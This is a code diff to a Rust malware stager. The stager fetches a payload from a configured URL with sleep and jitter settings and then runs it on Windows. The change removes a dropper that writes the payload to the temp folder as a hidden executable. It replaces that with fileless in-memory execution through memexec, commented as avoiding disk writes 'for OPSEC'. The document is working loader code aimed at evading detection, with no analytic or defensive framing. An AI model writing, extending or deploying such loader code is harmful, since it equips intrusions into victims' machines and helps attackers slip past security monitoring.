@@ -25,7 +25,7 @@ macro_rules! debug_print {
 struct StagerConfig {
     pub url: String,
     pub key: String,
-    pub exec_method: String,
+
     pub sleep_secs: u64,
     pub jitter_secs: u64,
     pub host_header: String,
@@ -59,7 +59,6 @@ fn load_stager_config() -> StagerConfig {
                     return StagerConfig {
                         url: parts[0].to_string(),
                         key: parts[1].to_string(),
-                        exec_method: parts[2].to_string(),
                         sleep_secs: parts[3].parse().unwrap_or(0),
                         jitter_secs: parts[4].parse().unwrap_or(0),
                         host_header: parts.get(5).unwrap_or(&"").to_string(),
@@ -74,7 +73,6 @@ fn load_stager_config() -> StagerConfig {
     StagerConfig {
         url: option_env!("STAGER_URL").unwrap_or("http://127.0.0.1:8080/api/payload").to_string(),
         key: option_env!("STAGER_KEY").unwrap_or("0000000000000000000000000000000000000000000000000000000000000000").to_string(),
-        exec_method: option_env!("STAGER_EXEC_METHOD").unwrap_or("drop").to_string(),
         sleep_secs: option_env!("STAGER_SLEEP_SECS").and_then(|s| s.parse().ok()).unwrap_or(0),
         jitter_secs: option_env!("STAGER_JITTER_SECS").and_then(|s| s.parse().ok()).unwrap_or(0),
         host_header: option_env!("STAGER_HOST_HEADER").unwrap_or("").to_string(),
@@ -413,33 +411,16 @@ fn main() {
     };
 
     // ─── Execute payload ───
-    if config.exec_method == "hollowing" {
-        debug_print!("Process hollowing not yet implemented, falling back to dropper...");
-    }
-    
-    // Dropper Execution (reliable fallback)
-    let temp_dir = std::env::temp_dir();
-    let payload_path = temp_dir.join(format!("{}.exe", std::time::UNIX_EPOCH.elapsed().unwrap().as_millis()));
-    
-    debug_print!("Dropping payload to {:?}", payload_path);
-    if let Err(_e) = std::fs::write(&payload_path, &payload) {
-        debug_print!("Failed to write payload to disk: {}", _e);
-        return;
-    }
-    
-    debug_print!("Executing payload...");
-    use std::os::windows::process::CommandExt;
-    const CREATE_NO_WINDOW: u32 = 0x08000000;
-    
-    match std::process::Command::new(&payload_path)
-        .creation_flags(CREATE_NO_WINDOW)
-        .spawn() 
-    {
-        Ok(_) => {
-            debug_print!("Payload executed successfully.");
-        }
-        Err(_e) => {
-            debug_print!("Failed to execute payload: {}", _e);
+    debug_print!("Executing payload in memory via memexec...");
+    unsafe {
+        // Attempt memory execution
+        match memexec::memexec_exe(&payload) {
+            Ok(_) => {
+                debug_print!("memexec completed successfully. Exiting.");
+            }
+            Err(_e) => {
+                debug_print!("memexec failed: {:?}. Exiting without dropping to disk for OPSEC.", _e);
+            }
         }
     }
 }
